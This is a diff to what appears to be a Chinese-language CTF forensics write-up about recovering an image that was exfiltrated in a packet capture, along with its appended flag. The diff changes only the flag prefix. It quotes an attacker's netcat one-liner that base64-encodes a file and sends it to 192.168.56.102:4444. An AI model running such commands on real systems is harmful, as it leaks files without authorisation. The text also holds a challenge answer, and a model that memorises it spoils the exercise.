@@ -41,7 +41,7 @@ verification:
 - **base64 + nc 外传**：`base64 f1ag.jpg | nc 192.168.56.102 4444` 把二进制图片编码成 ASCII 文本，避免二进制在终端/网络中的编码问题；攻击者接收 base64 后解码即可还原文件。`base64 f1ag.jpg > tmp.file` + `nc <ip> 4444 < tmp.file` 是失败后重试的变体（第一次漏了端口，报 `no port[s] to connect to`）。
 - **还原**：从 TCP 流中提取 base64 段（去掉 shell 提示符/命令回显/换行），`base64 -d` 解码；用命令中出现的 `sha256sum` 值校验完整性。
 - **尾部 flag**：JPG 以 `FF D9` 结束；出题人可能在 `FF D9` 之后追加明文 flag，`binwalk`/`strings`/010 Editor 搜索 `FF D9` 后的可读字符串即可。
-- **本题**：pcap 里的 shell 历史显示 root 用户、`/home/msfadmin`、`f1ag.jpg`、base64 外传到 `192.168.56.102:4444`；还原图片后在 JPG 末尾读到 `grodno{it5_was_t00_s1mple_=D}`。
+- **本题**：pcap 里的 shell 历史显示 root 用户、`/home/msfadmin`、`f1ag.jpg`、base64 外传到 `192.168.56.102:4444`；还原图片后在 JPG 末尾读到 `flag{it5_was_t00_s1mple_=D}`。
 
 ## 触发条件
 
